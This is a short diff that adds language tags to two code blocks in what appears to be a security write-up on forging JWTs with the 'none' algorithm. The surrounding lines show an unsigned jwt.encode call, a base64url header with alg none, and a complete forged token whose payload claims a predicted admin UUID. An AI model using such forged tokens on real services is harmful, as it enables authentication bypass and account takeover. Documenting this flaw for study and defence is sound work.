@@ -81,7 +81,7 @@ token = jwt.encode(payload, "", algorithm="none")
 
 **Manual construction of forged token:**
 
-```
+```text
 # Header (base64url of {"typ":"JWT","alg":"none"})
 eyJ0eXAiOiJKV1QiLCJhbGciOiJub25lIn0
 
@@ -168,7 +168,7 @@ function generateUUID() {
 }
 ```
 
-```
+```text
 # Encoded token (base64url header . base64url payload . [empty])
 eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VySWQiOiJQUkVESUNURURfQURNSU5fVVVJRCJ9.
 ```
